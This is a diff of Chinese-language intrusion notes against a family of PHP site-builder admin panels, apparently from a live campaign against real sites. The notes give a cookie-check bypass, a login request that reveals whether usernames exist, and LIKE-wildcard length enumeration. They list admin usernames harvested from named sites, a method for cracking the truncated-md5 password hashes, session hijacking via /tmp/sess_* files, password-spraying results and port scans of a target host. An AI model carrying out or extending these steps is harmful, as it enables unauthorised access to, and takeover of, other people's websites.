@@ -5,7 +5,7 @@
   - **实测绕过 cookie**: `365aixue=365aixue.com`(soft_enname=365aixue, devteam=365aixue.com)。全族通用(站群站同样模板 1484B)。
   - 备选: `?softautologin=Y` —— request.class.php 变量注册允许(不在黑名单)。
 - **oracle**: "你的密码错误!" = 用户名存在;"你的用户名不存在!" = 不存在;成功 → 跳转/成功登录。
-- **login.php + softautologin=Y（2026-09-23）**: `POST /zzadmin/login.php?softautologin=Y` + `dopost=login&userid=&pwd=<REDACTED> 可直接吃到上述三态（无 softautologin 时常被挡成「需在建站器中打开」）。LIKE `_`×N 枚举长度实证: weihua `addmin`=6（无第二 admin）; 588 `admin`=5; monroe `admin7799`=9; czsd `fha30fhg`=8。
+- **login.php + softautologin=Y（2026-09-23）**: `POST /zzadmin/login.php?softautologin=Y` + `dopost=login&userid=&pwd=&softautologin=Y` 可直接吃到上述三态（无 softautologin 时常被挡成「需在建站器中打开」）。LIKE `_`×N 枚举长度实证: weihua `addmin`=6（无第二 admin）; 588 `admin`=5; monroe `admin7799`=9; czsd `fha30fhg`=8。
 - 密码处理: `preg_replace('/[^0-9a-zA-Z_@!\.\-]/','',$pwd)` 后 `substr(md5(pwd),5,20)` → 库存 20-hex。破解: 对候选先 md5 再取 [5:25] 比对。
 - 认证 = **PHP session**（`jz_admin_*`）；浏览器 Cookie `JZuserid`/`JZLoginTime` 带 `__ckMd5=substr(md5(config_cookie_encode.value),0,16)` 完整性（`function_cookie.php`）。只改 JZuserid 无 session **进不了后台**。
 - **已控同机任意代码执行时**: 读 `/tmp/sess_*`（或 `session_save_path`）找 `jz_admin_id` + `admin_AllowAll` → 复用该 `PHPSESSID` 调 `file_manage_control`（比再爆破快）。
@@ -55,7 +55,7 @@ if($cuserLogin->getUserID()==-1){ redirect login; } // getUserID 读对象属性
 - 批量探活: `GET /zzadmin/login.php` Host=域名 → 1484B = 同系统活站。
 - 喷洒现状: admin7799 ~5400(含复用/特征表)全灭;站群抽样常见表 → 未中。只有拿到真正新词表再加大规模(用户强烈反对纯字典)。
 
-## 基础设施观测(monroe 38.14.14.77;经同族服务器 107.148.230.150 扫)
+## 基础设施观测(monroe 192.0.2.77;经同族服务器 192.0.2.150 扫)
 - TCP 1ms;开放: 21、80、888、3306。
 - 21 Pure-FTPd [privsep][TLS]: "private system - No anonymous";PASS → `421 Unable to read the indexed puredb file`(虚拟用户库损坏);凭据矩阵灭。
 - 888 Apache: 全部 Host/路径 403 —— 死。
